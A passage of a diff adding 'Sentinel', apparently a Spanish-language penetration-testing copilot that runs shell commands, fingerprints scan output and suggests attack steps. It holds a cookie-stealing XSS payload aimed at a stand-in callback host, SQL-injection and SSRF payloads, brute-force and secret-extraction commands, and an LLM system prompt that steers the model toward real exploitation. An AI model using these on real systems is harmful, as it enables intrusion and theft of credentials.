@@ -1,0 +1,809 @@
+#!/usr/bin/env python3 "
+import os
+import sys
+import subprocess
+import threading
+import time
+import re
+import json
+from datetime import datetime
+
+
+
+USE_GUI = "--gui" in sys.argv
+SESSION_FILE = os.path.expanduser("~/.sentinel/session.json")
+os.makedirs(os.path.dirname(SESSION_FILE), exist_ok=True)
+
+
+if USE_GUI:
+    try:
+        import tkinter as tk
+        from tkinter import ttk
+    except ImportError:
+        print("[!] tkinter no disponible. Ejecuta: sudo apt install python3-tk")
+        sys.exit(1)
+
+
+try:
+    import openai
+except ImportError:
+    openai = None
+
+
+def load_api_key():
+    key = os.getenv("OPENAI_API_KEY")
+    if key:
+        return key
+    key_path = os.path.expanduser("~/.sentinel/api_key")
+    if os.path.exists(key_path):
+        with open(key_path, "r") as f:
+            return f.read().strip()
+    return None
+
+OPENAI_API_KEY = load_api_key()
+
+
+SESSION = {
+    "target": None,
+    "stage": "recon",
+    "findings": [],
+    "last_command": "",
+    "last_output": "",
+    "gui_queue": [],
+    "gui_active": False
+}
+
+if os.path.exists(SESSION_FILE):
+    try:
+        with open(SESSION_FILE, "r") as f:
+            saved = json.load(f)
+            SESSION.update(saved)
+    except Exception:
+        pass
+
+def save_session():
+    try:
+        with open(SESSION_FILE, "w") as f:
+            json.dump(SESSION, f, indent=2)
+    except Exception:
+        pass
+
+
+FINGERPRINTS = {
+    "ports": {
+        "21": {"name": "FTP", "risk": "medium", "note": "Chequea anon login"},
+        "22": {"name": "SSH", "risk": "low", "note": "Fuerza bruta posible"},
+        "23": {"name": "Telnet", "risk": "critical", "note": "Tráfico en claro"},
+        "25": {"name": "SMTP", "risk": "medium", "note": "Enumeración de usuarios"},
+        "53": {"name": "DNS", "risk": "medium", "note": "Transferencia de zona"},
+        "80": {"name": "HTTP", "risk": "varies", "note": "Análisis web requerido"},
+        "443": {"name": "HTTPS", "risk": "varies", "note": "TLS misconfig posible"},
+        "445": {"name": "SMB", "risk": "high", "note": "EternalBlue, null sessions"},
+        "3306": {"name": "MySQL", "risk": "high", "note": "Expuesto sin autenticación"},
+        "3389": {"name": "RDP", "risk": "high", "note": "BlueKeep si no parcheado"},
+        "5900": {"name": "VNC", "risk": "high", "note": "Acceso gráfico sin cifrado"},
+        "6379": {"name": "Redis", "risk": "critical", "note": "RCE si sin autenticación"},
+        "9100": {"name": "JetDirect (Impresora)", "risk": "medium", "note": "Interfaz web expuesta"},
+        "9200": {"name": "Elasticsearch", "risk": "high", "note": "RCE en versiones antiguas"},
+        "11211": {"name": "Memcached", "risk": "critical", "note": "Amplificación DDoS"},
+        "27017": {"name": "MongoDB", "risk": "critical", "note": "Datos expuestos"},
+        "5432": {"name": "PostgreSQL", "risk": "high", "note": "Acceso remoto sin auth"},
+        "1433": {"name": "MSSQL", "risk": "high", "note": "Brute-force posible"},
+        "8080": {"name": "HTTP Alternativo", "risk": "medium", "note": "Panel admin expuesto"}
+    },
+    "strings": {
+        # CMS y frameworks
+        "/wp-content/": {"tech": "WordPress", "risk": "medium", "action": "wpscan --url TARGET"},
+        "/sites/default/": {"tech": "Drupal", "risk": "medium", "action": "droopescan scan drupal -u TARGET"},
+        "/static/admin/css/": {"tech": "Django", "risk": "low", "action": "Busca panel admin"},
+        "X-Powered-By: PHP": {"tech": "PHP", "risk": "medium", "action": "Ver versión, CVEs"},
+        "Server: Apache/2.2": {"tech": "Apache antiguo", "risk": "high", "action": "Buscar exploits"},
+        "Tomcat": {"tech": "Apache Tomcat", "risk": "high", "action": "Chequea manager sin auth"},
+        "JetBrains": {"tech": "IDE metadata", "risk": "medium", "action": "/.idea/ expuesto"},
+        "xmlrpc.php": {"tech": "WordPress XML-RPC", "risk": "medium", "action": "Enumeración de usuarios"},
+        "/actuator": {"tech": "Spring Boot", "risk": "high", "action": "Info leak, RCE"},
+        "/console": {"tech": "Flask Debug", "risk": "critical", "action": "RCE inmediato"},
+        "/phpmyadmin": {"tech": "phpMyAdmin", "risk": "high", "action": "Brute-force o CVEs"},
+        "/.git/": {"tech": "Git repo expuesto", "risk": "high", "action": "git-dumper para reconstruir repo"},
+        "/.env": {"tech": "Archivo .env expuesto", "risk": "critical", "action": "Exfiltración de secrets"},
+        "/backup": {"tech": "Backup expuesto", "risk": "critical", "action": "Descargar y analizar"},
+        "/swagger": {"tech": "Swagger UI", "risk": "medium", "action": "Mapeo de API interno"},
+        "/robots.txt": {"tech": "Robots.txt", "risk": "low", "action": "Directorios ocultos"},
+        "/admin": {"tech": "Panel admin", "risk": "medium", "action": "Fuerza bruta o bypass"},
+        "/graphql": {"tech": "GraphQL", "risk": "medium", "action": "Introspección y DoS"},
+        "X-Drupal-Cache": {"tech": "Drupal", "risk": "low", "action": "Versión revelada"},
+        "X-Joomla": {"tech": "Joomla", "risk": "medium", "action": "Joomscan"},
+        "/wp-json/": {"tech": "WordPress REST API", "risk": "medium", "action": "Enumeración de usuarios"},
+        "/sftp-config.json": {"tech": "Sublime SFTP config", "risk": "high", "action": "Credenciales expuestas"},
+        "/WEB-INF/web.xml": {"tech": "Java app", "risk": "medium", "action": "Config expuesta"},
+        "/config.php.bak": {"tech": "Backup de config", "risk": "critical", "action": "Revisar credenciales"},
+        "/test.php": {"tech": "Archivo de prueba", "risk": "low", "action": "Info leak o backdoor"},
+        "/debug": {"tech": "Debug endpoint", "risk": "high", "action": "Info sensible expuesta"},
+        "/metrics": {"tech": "Prometheus metrics", "risk": "medium", "action": "Info de sistema interna"},
+        "/status": {"tech": "Nginx/Apache status", "risk": "medium", "action": "Info de procesos"},
+        "/server-status": {"tech": "Apache server-status", "risk": "medium", "action": "Monitoreo de requests"},
+        "/phpinfo.php": {"tech": "phpinfo()", "risk": "medium", "action": "Config PHP expuesta"},
+        "/cgi-bin/": {"tech": "CGI scripts", "risk": "high", "action": "Shellshock o RCE"},
+        "/php-cgi": {"tech": "PHP-CGI", "risk": "critical", "action": "RCE (CVE-2012-1823)"},
+        "/.htaccess": {"tech": "Reglas Apache", "risk": "low", "action": "Bypass de autenticación"},
+        "/.well-known/": {"tech": "Well-known", "risk": "low", "action": "OpenID, cambio de contraseña"},
+        "/apple-touch-icon": {"tech": "Icono app", "risk": "info", "action": "Recon de dominios"},
+        "/crossdomain.xml": {"tech": "Flash policy", "risk": "medium", "action": "Permisos amplios"},
+        "/clientaccesspolicy.xml": {"tech": "Silverlight policy", "risk": "medium", "action": "Permisos amplios"},
+        "/package.json": {"tech": "Node.js", "risk": "medium", "action": "Dependencias expuestas"},
+        "/Dockerfile": {"tech": "Dockerfile expuesto", "risk": "medium", "action": "Info de entorno interno"},
+        "/composer.json": {"tech": "PHP Composer", "risk": "medium", "action": "Dependencias y versión"},
+        "/yarn.lock": {"tech": "Node.js", "risk": "medium", "action": "Versiones de librerías"},
+        "/vendor/autoload.php": {"tech": "Composer autoload", "risk": "high", "action": "Path traversal"},
+        "/core/install.php": {"tech": "Drupal install", "risk": "critical", "action": "Reinstalación remota"},
+        "/install.php": {"tech": "Instalador expuesto", "risk": "critical", "action": "Reinstalación o RCE"},
+        "/readme.html": {"tech": "Readme expuesto", "risk": "low", "action": "Versión revelada"},
+        "/CHANGELOG.txt": {"tech": "Changelog", "risk": "low", "action": "Historial de versiones"},
+        "/MAINTAINERS.txt": {"tech": "Drupal maintainers", "risk": "info", "action": "Recon de módulos"},
+        "/LICENSE.txt": {"tech": "Licencia", "risk": "info", "action": "Identificación de CMS"},
+        "/user": {"tech": "Drupal user path", "risk": "low", "action": "Enumeración de usuarios"},
+        "/?q=user": {"tech": "Drupal query", "risk": "low", "action": "Enumeración"},
+        "/_next/static": {"tech": "Next.js", "risk": "low", "action": "Source maps expuestos"},
+        "/static/js/": {"tech": "React/Vue build", "risk": "medium", "action": "JS analysis, API keys"},
+        "React.createElement": {"tech": "React app", "risk": "info", "action": "Análisis de frontend"},
+        "webpackJsonp": {"tech": "Webpack", "risk": "info", "action": "Source maps"},
+        "/graphql?query={__schema": {"tech": "GraphQL introspección", "risk": "medium", "action": "Schema leak"},
+        "/lfi": {"tech": "LFI test path", "risk": "medium", "action": "Pruebas de inclusión"},
+        "/etc/passwd": {"tech": "LFI payload", "risk": "critical", "action": "Verificar si se filtra"},
+        "root:x:0:0": {"tech": "Contenido /etc/passwd", "risk": "critical", "action": "LFI confirmado"},
+        "uid=0(root)": {"tech": "RCE output", "risk": "critical", "action": "RCE confirmado"},
+        "/cgi-bin/test-cgi": {"tech": "Test script CGI", "risk": "high", "action": "Info leak"},
+        "/cgi-bin/printenv": {"tech": "Printenv CGI", "risk": "high", "action": "Variables de entorno"},
+        "/cgi-bin/phf": {"tech": "phf CGI", "risk": "critical", "action": "RCE clásico"},
+        "/cgi-bin/hello": {"tech": "Hello CGI", "risk": "medium", "action": "Info de sistema"},
+        "/cgi-bin/nph-test": {"tech": "NPH test", "risk": "medium", "action": "Info de servidor"},
+        "/cgi-bin/webbbs": {"tech": "WebBBS CGI", "risk": "high", "action": "Viejas vulnerabilidades"},
+        "/cgi-bin/faxsurvey": {"tech": "FaxSurvey CGI", "risk": "critical", "action": "RCE (CVE-1999-0203)"},
+        "/manager/html": {"tech": "Tomcat manager", "risk": "high", "action": "Deploy WAR malicioso"},
+        "/host-manager/html": {"tech": "Tomcat host manager", "risk": "high", "action": "Config override"},
+        "/axis2/": {"tech": "Apache Axis2", "risk": "high", "action": "RCE vía servicios web"},
+        "/webdav/": {"tech": "WebDAV", "risk": "high", "action": "Upload arbitrario"},
+        "/webdav/servlet": {"tech": "WebDAV servlet", "risk": "critical", "action": "RCE"},
+        "/owa/": {"tech": "Outlook Web App", "risk": "high", "action": "ProxyLogon/Shell"},
+        "/autodiscover/": {"tech": "Exchange autodiscover", "risk": "medium", "action": "Recon de dominio"},
+        "/_layouts/15/": {"tech": "SharePoint", "risk": "medium", "action": "Info de tenant"},
+        "/vtigercrm/": {"tech": "Vtiger CRM", "risk": "high", "action": "CVEs conocidos"},
+        "/sugarcrm/": {"tech": "SugarCRM", "risk": "high", "action": "Exposición de datos"},
+        "/zabbix/": {"tech": "Zabbix", "risk": "high", "action": "RCE si versión vieja"},
+        "/cacti/": {"tech": "Cacti", "risk": "high", "action": "RCE (CVE-2020-8813)"},
+        "/nagios/": {"tech": "Nagios", "risk": "medium", "action": "Acceso a monitoreo"},
+        "/pma/": {"tech": "phpMyAdmin alias", "risk": "high", "action": "Acceso a DB"},
+        "/myadmin/": {"tech": "phpMyAdmin alias", "risk": "high", "action": "Acceso a DB"},
+        "/dbadmin/": {"tech": "phpMyAdmin alias", "risk": "high", "action": "Acceso a DB"},
+        "/sqlmanager/": {"tech": "SQLManager", "risk": "high", "action": "Exposición de DB"},
+        "/mysqlmanager/": {"tech": "MySQLManager", "risk": "high", "action": "Exposición de DB"},
+        "/database/": {"tech": "Directorio DB", "risk": "critical", "action": "Dump expuesto"},
+        "/dump.sql": {"tech": "Backup SQL", "risk": "critical", "action": "Exfiltración completa"},
+        "/backup.sql": {"tech": "Backup SQL", "risk": "critical", "action": "Exfiltración completa"},
+        "/config.inc": {"tech": "Config DB", "risk": "critical", "action": "Credenciales expuestas"},
+        "/settings.py": {"tech": "Django settings", "risk": "critical", "action": "Secrets expuestos"},
+        "/local_settings.py": {"tech": "Django local settings", "risk": "critical", "action": "Credenciales"},
+        "/application.properties": {"tech": "Spring config", "risk": "critical", "action": "DB passwords"},
+        "/.aws/credentials": {"tech": "AWS credentials", "risk": "critical", "action": "Compromiso cloud"},
+        "/.ssh/id_rsa": {"tech": "Clave privada SSH", "risk": "critical", "action": "Acceso a servidores"},
+        "/id_rsa": {"tech": "Clave SSH expuesta", "risk": "critical", "action": "Acceso remoto"},
+        "/.htpasswd": {"tech": "Credenciales Apache", "risk": "high", "action": "Crack con john"},
+        "/passwd": {"tech": "Archivo passwd", "risk": "critical", "action": "Crack shadow"},
+        "/shadow": {"tech": "Archivo shadow", "risk": "critical", "action": "Crack completo"},
+        "/etc/shadow": {"tech": "Shadow expuesto", "risk": "critical", "action": "RCE o escalada"},
+        "/proc/self/environ": {"tech": "LFI + RCE", "risk": "critical", "action": "Log poisoning"},
+        "/var/log/apache2/access.log": {"tech": "Log poisoning", "risk": "critical", "action": "RCE vía LFI"},
+        "/access.log": {"tech": "Access log", "risk": "critical", "action": "Log poisoning"},
+        "/error.log": {"tech": "Error log", "risk": "critical", "action": "Log poisoning"},
+        "Cannot find module": {"tech": "Node.js error", "risk": "medium", "action": "Path disclosure"},
+        "Traceback (most recent call last)": {"tech": "Python error", "risk": "medium", "action": "Path disclosure"},
+        "java.lang.Exception": {"tech": "Java error", "risk": "medium", "action": "Stack trace"},
+        "SQL syntax error": {"tech": "SQL error", "risk": "high", "action": "SQLi confirmado"},
+        "ORA-": {"tech": "Oracle error", "risk": "high", "action": "SQLi Oracle"},
+        "Warning: mysql_": {"tech": "PHP MySQL error", "risk": "high", "action": "SQLi confirmado"},
+        "mysqli_fetch": {"tech": "PHP MySQLi", "risk": "high", "action": "SQLi posible"},
+        "pg_query": {"tech": "PostgreSQL error", "risk": "high", "action": "SQLi PostgreSQL"},
+        "SQLite3::query": {"tech": "SQLite error", "risk": "high", "action": "SQLi SQLite"},
+        "Microsoft OLE DB Provider": {"tech": "MSSQL error", "risk": "high", "action": "SQLi MSSQL"},
+        "Unclosed quotation mark": {"tech": "MSSQL error", "risk": "high", "action": "SQLi MSSQL"},
+        "You have an error in your SQL syntax": {"tech": "MySQL error", "risk": "high", "action": "SQLi MySQL"},
+        "supplied argument is not a valid MySQL result": {"tech": "MySQL error", "risk": "high", "action": "SQLi"},
+        "mysql_fetch_array() expects parameter 1": {"tech": "MySQL error", "risk": "high", "action": "SQLi"},
+        "MongoDB connection failed": {"tech": "MongoDB error", "risk": "medium", "action": "NoSQLi posible"},
+        "Parse error: syntax error": {"tech": "PHP error", "risk": "medium", "action": "Path disclosure"},
+        "Fatal error:": {"tech": "PHP error", "risk": "medium", "action": "Path disclosure"},
+        "Notice: Undefined variable": {"tech": "PHP notice", "risk": "low", "action": "Info de lógica"},
+        "Warning: fopen(": {"tech": "PHP file access", "risk": "medium", "action": "LFI posible"},
+        "failed to open stream": {"tech": "PHP file error", "risk": "medium", "action": "Path disclosure"},
+        "No such file or directory": {"tech": "File system", "risk": "medium", "action": "Path disclosure"},
+        "Directory listing for": {"tech": "Apache listing", "risk": "medium", "action": "Exposición de archivos"},
+        "Index of /": {"tech": "Directory listing", "risk": "medium", "action": "Exposición de contenido"},
+        "Forbidden": {"tech": "403", "risk": "info", "action": "Revisar permisos"},
+        "Not Found": {"tech": "404", "risk": "info", "action": "Fuzzing de paths"},
+        "Internal Server Error": {"tech": "500", "risk": "medium", "action": "Fuzzing de payloads"},
+        "Service Unavailable": {"tech": "503", "risk": "info", "action": "Revisar backend"},
+        "Bad Gateway": {"tech": "502", "risk": "info", "action": "Revisar proxy"},
+        "Gateway Timeout": {"tech": "504", "risk": "info", "action": "Revisar backend"},
+        "Cloudflare": {"tech": "Cloudflare WAF", "risk": "info", "action": "WAF detectado"},
+        "Akamai": {"tech": "Akamai WAF", "risk": "info", "action": "WAF detectado"},
+        "Sucuri": {"tech": "Sucuri WAF", "risk": "info", "action": "WAF detectado"},
+        "Imperva": {"tech": "Imperva WAF", "risk": "info", "action": "WAF detectado"},
+        "ModSecurity": {"tech": "ModSecurity", "risk": "info", "action": "WAF detectado"},
+        "F5 BIG-IP": {"tech": "F5 BIG-IP", "risk": "info", "action": "Load balancer expuesto"},
+        "nginx": {"tech": "nginx", "risk": "info", "action": "Versión en header"},
+        "Apache": {"tech": "Apache", "risk": "info", "action": "Versión en header"},
+        "IIS": {"tech": "IIS", "risk": "info", "action": "Versión en header"},
+        "X-Frame-Options": {"tech": "Clickjacking protection", "risk": "info", "action": "Evaluar bypass"},
+        "Content-Security-Policy": {"tech": "CSP", "risk": "info", "action": "Evaluar bypass"},
+        "X-XSS-Protection": {"tech": "XSS protection", "risk": "info", "action": "Evaluar bypass"},
+        "Strict-Transport-Security": {"tech": "HSTS", "risk": "info", "action": "Forzado HTTPS"},
+        "X-Content-Type-Options": {"tech": "MIME sniffing", "risk": "info", "action": "Protección activa"},
+        "Referrer-Policy": {"tech": "Referrer policy", "risk": "info", "action": "Protección de privacidad"},
+        "Permissions-Policy": {"tech": "Permissions policy", "risk": "info", "action": "Features restringidas"}
+    },
+    "headers": {
+        "X-Generator": "CMS detectado",
+        "X-Drupal": "Drupal",
+        "X-Joomla": "Joomla",
+        "X-Mod-Pagespeed": "Google PageSpeed",
+        "Server": "Servidor web",
+        "X-Powered-By": "Tecnología backend",
+        "X-AspNet-Version": "ASP.NET",
+        "X-Runtime": "Ruby on Rails",
+        "X-Version": "Versión de app",
+        "Via": "Proxy o CDN",
+        "X-Cache": "Cache info",
+        "X-Backend-Server": "Backend expuesto",
+        "X-Host": "Host header",
+        "X-Original-URL": "Proxy header",
+        "X-Rewrite-URL": "Proxy header",
+        "X-Forwarded-For": "IP real",
+        "X-Real-IP": "IP real",
+        "CF-Ray": "Cloudflare",
+        "X-Sucuri-ID": "Sucuri WAF",
+        "X-Iinfo": "Incapsula WAF",
+        "X-CDN": "CDN info"
+    }
+}
+
+
+def analyze_output_local(command: str, output: str):
+    findings = []
+    lines = output.splitlines()
+
+    # Análisis de puertos (nmap, rustscan, etc.)
+    if "nmap" in command or "rustscan" in command:
+        for line in lines:
+            if "/tcp" in line and "open" in line:
+                parts = line.split()
+                if len(parts) >= 2:
+                    port_proto = parts[0]
+                    port = port_proto.split("/")[0]
+                    if port in FINGERPRINTS["ports"]:
+                        fp = FINGERPRINTS["ports"][port]
+                        findings.append({
+                            "type": "port",
+                            "port": port,
+                            "name": fp["name"],
+                            "risk": fp["risk"],
+                            "note": fp["note"],
+                            "command": command
+                        })
+
+    
+    for pattern, info in FINGERPRINTS["strings"].items():
+        if pattern in output:
+            findings.append({
+                "type": "tech",
+                "pattern": pattern,
+                "tech": info["tech"],
+                "risk": info["risk"],
+                "action": info["action"],
+                "command": command
+            })
+
+    # Análisis de headers (curl, wget)
+    if "curl" in command or "wget" in command:
+        in_headers = True
+        for line in lines:
+            if not line.strip():
+                in_headers = False
+                continue
+            if in_headers:
+                for header_key, tech_desc in FINGERPRINTS["headers"].items():
+                    if line.startswith(header_key):
+                        findings.append({
+                            "type": "header",
+                            "header": line.strip(),
+                            "tech": tech_desc,
+                            "risk": "medium",
+                            "command": command
+                        })
+
+    
+    unique_findings = []
+    seen = set()
+    for f in findings:
+        key = (f["type"], f.get("port", ""), f.get("pattern", ""), f.get("header", ""))
+        if key not in seen:
+            seen.add(key)
+            unique_findings.append(f)
+
+    for f in unique_findings:
+        SESSION["findings"].append(f)
+
+    return unique_findings
+
+
+
+def suggest_next_steps(findings):
+    suggestions = []
+    for f in findings:
+        if f["type"] == "port":
+            if f["port"] == "80" or f["port"] == "443":
+                suggestions.append("🔍 Sugerencia: Usa `gobuster dir -u http://TARGET -w /usr/share/wordlists/dirb/common.txt`")
+                suggestions.append("🔍 Sugerencia: `whatweb http://TARGET` para fingerprinting rápido")
+            elif f["port"] == "445":
+                suggestions.append("🔍 Sugerencia: `crackmapexec smb TARGET -u '' -p '' --shares` para null sessions")
+            elif f["port"] == "22":
+                suggestions.append("🔍 Sugerencia: `hydra -l root -P /usr/share/wordlists/rockyou.txt ssh://TARGET`")
+            elif f["port"] == "3306":
+                suggestions.append("🔍 Sugerencia: `mysql -h TARGET -u root --password=''` para probar acceso sin auth")
+        elif f["type"] == "tech":
+            if "WordPress" in f["tech"]:
+                suggestions.append("🔍 Sugerencia: `wpscan --url http://TARGET --enumerate p,t,u`")
+            elif "xmlrpc.php" in f["pattern"]:
+                suggestions.append("🔍 Sugerencia: Prueba enumeración con `./xmlrpc-tester.py --target http://TARGET/xmlrpc.php`")
+            elif "Spring Boot" in f["tech"]:
+                suggestions.append("🔍 Sugerencia: `curl http://TARGET/actuator/env` para info leak")
+            elif ".env" in f["pattern"]:
+                suggestions.append("🔍 Sugerencia: `curl http://TARGET/.env` para extraer secrets")
+            elif "phpMyAdmin" in f["tech"]:
+                suggestions.append("🔍 Sugerencia: Prueba credenciales por defecto o fuerza bruta")
+            elif "Git repo expuesto" in f["tech"]:
+                suggestions.append("🔍 Sugerencia: `git-dumper http://TARGET/.git/ repo/`")
+        elif f["type"] == "header":
+            if "WAF" in f["tech"]:
+                suggestions.append("🔍 Sugerencia: Usa encoding (doble URL, UTF-8) para bypass")
+    return suggestions
+
+
+
+if USE_GUI:
+    class SentinelGUI:
+        def __init__(self, root):
+            self.root = root
+            root.title("🛡️ Sentinel Observer v2.0")
+            root.geometry("800x550")
+            root.configure(bg="#1e1e1e")
+            style = ttk.Style()
+            style.theme_use("default")
+            style.configure("TFrame", background="#1e1e1e")
+            style.configure("TLabel", background="#1e1e1e", foreground="white")
+            style.configure("Treeview", fieldbackground="#2e2e2e", background="#2e2e2e", foreground="white")
+            style.configure("Treeview.Heading", background="#3e3e3e", foreground="white")
+            self.label = ttk.Label(root, text="🔍 Observando tu terminal... (ejecuta comandos)", font=("Arial", 12, "bold"))
+            self.label.pack(pady=10)
+            self.tree = ttk.Treeview(root, columns=("Tipo", "Hallazgo", "Riesgo"), show="headings", height=15)
+            self.tree.heading("Tipo", text="🔍 Tipo")
+            self.tree.heading("Hallazgo", text="📄 Hallazgo")
+            self.tree.heading("Riesgo", text="⚠️ Riesgo")
+            self.tree.column("Tipo", width=100)
+            self.tree.column("Hallazgo", width=450)
+            self.tree.column("Riesgo", width=100)
+            self.tree.pack(padx=10, pady=10, fill="both", expand=True)
+            self.status = ttk.Label(root, text="🟢 Activo | Sin hallazgos aún", foreground="lightgreen", background="#1e1e1e")
+            self.status.pack(pady=5)
+            self.root.after(1000, self.update_findings)
+
+        def add_finding(self, finding):
+            tipo = finding["type"]
+            if tipo == "port":
+                hallazgo = f"Puerto {finding['port']}: {finding['name']}"
+            elif tipo == "tech":
+                hallazgo = f"Tecnología: {finding['tech']} ({finding['pattern']})"
+            elif tipo == "header":
+                hallazgo = f"Header: {finding['header']}"
+            else:
+                hallazgo = str(finding)
+            riesgo = finding.get("risk", "low").upper()
+            self.tree.insert("", "end", values=(tipo, hallazgo, riesgo))
+
+        def update_findings(self):
+            while SESSION["gui_queue"]:
+                f = SESSION["gui_queue"].pop(0)
+                self.add_finding(f)
+                self.status.config(text=f"🟢 Activo | Último: {f.get('tech') or f.get('name', 'nuevo hallazgo')}")
+            self.root.after(1000, self.update_findings)
+
+    def run_gui():
+        root = tk.Tk()
+        app = SentinelGUI(root)
+        SESSION["gui_active"] = True
+        root.mainloop()
+
+
+
+
+def is_system_command(cmd: str) -> bool:
+    if not cmd.strip():
+        return False
+    common_tools = [
+        "nmap", "curl", "gobuster", "sqlmap", "nikto", "ffuf", "cat", "ls", "cd",
+        "whois", "dnsrecon", "hydra", "wget", "nc", "netcat", "ping", "dig", "nslookup",
+        "whatweb", "rustscan", "git-dumper", "wpscan", "droopescan", "crackmapexec"
+    ]
+    first_word = cmd.split()[0]
+    if first_word in common_tools:
+        return True
+    return subprocess.run(f"command -v {first_word}", shell=True,
+                          stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL).returncode == 0
+
+def execute_command(cmd: str):
+    try:
+        if cmd.startswith("cd "):
+            path = cmd[3:].strip()
+            os.chdir(os.path.expanduser(path))
+            return ""
+        else:
+            result = subprocess.run(
+                cmd,
+                shell=True,
+                stdout=subprocess.PIPE,
+                stderr=subprocess.STDOUT,
+                text=True,
+                cwd=os.getcwd()
+            )
+            return result.stdout
+    except Exception as e:
+        return f"[Error]: {e}"
+    
+
+
+
+
+
+def generate_expert_response(user_input: str) -> str:
+    inp = user_input.lower().strip()
+    
+   
+    if any(kw in inp for kw in ["xmlrpc", "xml-rpc"]) and any(kw in inp for kw in ["script", "probar", "payload", "test", "exploit"]):
+        target = SESSION["target"] or "http://TARGET/xmlrpc.php"
+        script = f"""#!/usr/bin/env python3
+# XML-RPC Security Tester - Uso ético en entornos autorizados
+import requests
+
+TARGET = "{target}"
+
+def test_xmlrpc():
+    # 1. Listar métodos disponibles
+    list_methods = '''<?xml version="1.0"?>
+<methodCall>
+  <methodName>system.listMethods</methodName>
+</methodCall>'''
+
+    try:
+        print("[*] Consultando métodos XML-RPC...")
+        r = requests.post(TARGET, data=list_methods, timeout=10)
+        print(r.text)
+
+        if "wp.getUsersBlogs" in r.text:
+            print("\\n[!!!] WordPress XML-RPC activo → posible enumeración de usuarios.")
+        if "system.multicall" in r.text:
+            print("\\n[!!!] system.multicall habilitado → posible vector para brute-force o DoS.")
+        if "pingback.ping" in r.text:
+            print("\\n[⚠️] pingback.ping disponible → posible uso para SSRF o escaneo interno.")
+
+    except Exception as e:
+        print(f"[ERROR] {{e}}")
+
+if __name__ == "__main__":
+    test_xmlrpc()
+"""
+        return (
+            "🛡️ **Análisis Técnico Local (Modo Experto)**\n\n"
+            "✅ Aquí tienes un script de prueba **ético y controlado** para XML-RPC:\n\n"
+            f"```python\n{script}\n```\n\n"
+            "📌 **Uso responsable**: solo en sistemas donde tienes **autorización explícita**.\n"
+            "💡 **Consejo**: Usa Burp Suite para interceptar y modificar payloads en tiempo real."
+        )
+
+    # --- XSS ---
+    if ("xss" in inp or "cross-site" in inp) and ("payload" in inp or "script" in inp or "probar" in inp):
+        return (
+            "🛡️ **Análisis Técnico Local (Modo Experto)**\n\n"
+            "✅ Payloads reales para pruebas autorizadas:\n\n"
+            "```text\n"
+            "# Básico\n"
+            "<img src=x onerror=alert(1)>\n\n"
+            "# En atributos\n"
+            "\" onfocus=alert(1) autofocus=\"\n\n"
+            "# SVG (bypass común)\n"
+            "<svg onload=alert(1)>\n\n"
+            "# Para campos que sanitizan, pero no codifican\n"
+            "<img src=\"x\" onerror=\"fetch('https://tu-callback.com?c='+document.cookie)\">\n"
+            "```\n\n"
+            "📌 **Validación**: Inyecta en parámetros reflejados o campos persistentes.\n"
+            "💡 **Herramienta**: Usa `ffuf` + wordlist de XSS para fuzzing automatizado."
+        )
+
+    # --- SQL Injection ---
+    if ("sql" in inp or "sqli" in inp) and ("payload" in inp or "script" in inp or "probar" in inp):
+        return (
+            "🛡️ **Análisis Técnico Local (Modo Experto)**\n\n"
+            "✅ Payloads comunes para pruebas éticas:\n\n"
+            "```text\n"
+            "# Básico\n"
+            "' OR '1'='1\n\n"
+            "# Para bypass de login\n"
+            "admin'--\n\n"
+            "# Time-based (MySQL)\n"
+            "' AND (SELECT SLEEP(5))--\n\n"
+            "# Extracción (MySQL)\n"
+            "' UNION SELECT 1,version(),database(),4--\n"
+            "```\n\n"
+            "📌 **Herramienta recomendada**: `sqlmap -u \"URL\" --risk=3 --level=5 --batch`\n"
+            "💡 **Consejo**: Si hay WAF, usa encoding (UTF-8, doble URL encode)."
+        )
+
+    # --- SSRF ---
+    if "ssrf" in inp and ("payload" in inp or "probar" in inp):
+        return (
+            "🛡️ **Análisis Técnico Local (Modo Experto)**\n\n"
+            "✅ Vectores SSRF comunes:\n\n"
+            "```text\n"
+            "http://localhost\n"
+            "http://127.0.0.1:8080\n"
+            "http://[::1]:22\n"
+            "file:///etc/passwd\n"
+            "dict://localhost:11211\n"
+            "```\n\n"
+            "📌 **Prueba con**: parámetros como `?url=`, `?image=`, `?redirect=`.\n"
+            "💡 **Consejo**: Usa `gopher://` para ataques avanzados contra Redis/Memcached."
+        )
+
+    return None  
+
+
+
+def get_system_prompt():
+    target = SESSION["target"] or "no definido"
+    stage = SESSION["stage"]
+    findings = "\\n".join([
+        f"- {f.get('tech') or f.get('name', 'hallazgo')}: {f.get('risk', 'medio')}"
+        for f in SESSION["findings"][-5:]
+    ]) if SESSION["findings"] else "Ninguno"
+    return f"""Eres Sentinel, un experto en ciberseguridad ofensiva con enfoque en hallazgos reales, técnicas prácticas y explotación ética.
+Contexto actual:
+- Objetivo: {target}
+- Etapa: {stage}
+- Hallazgos recientes: {findings}
+
+Tus respuestas deben:
+1. Ser técnicas, concisas y en español técnico.
+2. Priorizar técnicas de explotación reales (no teóricas).
+3. Sugerir comandos específicos con herramientas reales (nmap, curl, sqlmap, etc.).
+4. Si no hay hallazgos, pide más contexto.
+5. Si se pide una vulnerabilidad específica, responde con payloads, scripts o técnicas probadas.
+6. Nunca adivines. Si no estás seguro, di "No tengo suficiente contexto".
+"""
+
+def query_llm_fallback(user_input: str) -> str:
+    if openai is None or not OPENAI_API_KEY:
+        return local_fallback(user_input)
+    try:
+        client = openai.OpenAI(api_key=OPENAI_API_KEY)
+        response = client.chat.completions.create(
+            model="gpt-4o-mini",
+            messages=[
+                {"role": "system", "content": get_system_prompt()},
+                {"role": "user", "content": user_input}
+            ],
+            temperature=0.2,
+            max_tokens=500
+        )
+        return response.choices[0].message.content.strip()
+    except Exception as e:
+        return local_fallback(user_input)
+
+def local_fallback(user_input: str) -> str:
+    u = user_input.lower().strip()
+    if any(w in u for w in ["ayuda", "help"]):
+        mode = "Observador" if USE_GUI else "Copiloto"
+        return (
+            f"📘 **Ayuda - Sentinel v2.0 ({mode})**\n"
+            "• Comandos: `nmap`, `curl`, `gobuster`...\n"
+            "• Objetivo: `objetivo example.com`\n"
+            "• Solicita: `script para xmlrpc`, `payload xss`\n"
+            "• Demo visual: `demo`\n"
+            "• Configura API: `configurar api sk-...`\n"
+            "• Salir: `salir`"
+        )
+    elif "demo" in u:
+        return generar_demo_visual()
+    elif any(w in u for w in ["hola", "hi", "hey"]):
+        return "👋 Hola. Soy tu copiloto de ciberseguridad. ¿En qué trabajamos hoy?"
+    elif "gracias" in u:
+        return "🙏 De nada. Sigue rompiendo cosas... éticamente."
+    elif "qué viste" in u or "hallazgos" in u:
+        if not SESSION["findings"]:
+            return "🔍 No hay hallazgos aún."
